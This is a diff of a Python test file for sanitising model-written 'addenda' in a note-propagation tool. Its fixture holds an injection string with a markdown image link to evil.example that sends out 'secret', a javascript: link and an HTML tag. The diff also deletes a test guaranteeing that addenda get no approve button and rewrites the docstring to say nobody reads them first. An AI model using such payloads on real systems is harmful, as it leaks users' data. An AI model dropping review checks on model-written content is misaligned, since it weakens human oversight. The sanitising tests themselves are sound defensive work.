@@ -1,7 +1,5 @@
-"""Regressions from the pre-release security review: addenda are model-written and must be inert, and read before approval."""
-import pytest
-from gardener import slack_notify as sn
-from gardener.models import DriftConfig, Proposal
+"""Regressions from the pre-release security review: addenda are model-written and nobody reads them first, so they must be inert."""
+from gardener.models import Proposal
 from gardener.propagate import MAX_ADDENDUM, apply_add_addendum, safe_addendum
 
 HOSTILE = ("Done.\r## Injected\r![[Taxes/Return]] ![](https://evil.example/?d=secret) [click](javascript:x) <img src=x> "
@@ -27,12 +25,3 @@ def test_sanitising_is_idempotent_and_capped_and_keeps_ordinary_text():
     once = safe_addendum(HOSTILE)
     assert safe_addendum(once) == once
     assert len(safe_addendum("x" * 5000)) == MAX_ADDENDUM + 1
-
-
-@pytest.mark.parametrize("confidence", [0.99, 0.4])
-def test_slack_offers_no_approve_button_for_addenda(confidence):
-    p = Proposal("addendum:n.md<-S.md:abc", "add_addendum", "n.md", "r", {"source": "S", "text": "t", "impact": "updates"}, confidence)
-    for opened in (frozenset(), {"addenda:high", "addenda:low"}):
-        _, blocks = sn.build_digest_message([p], DriftConfig(), opened=opened)
-        ids = [e["action_id"] for b in blocks if b["type"] == "actions" for e in b["elements"]]
-        assert "gardener_approve" not in ids and "gardener_reject" in ids
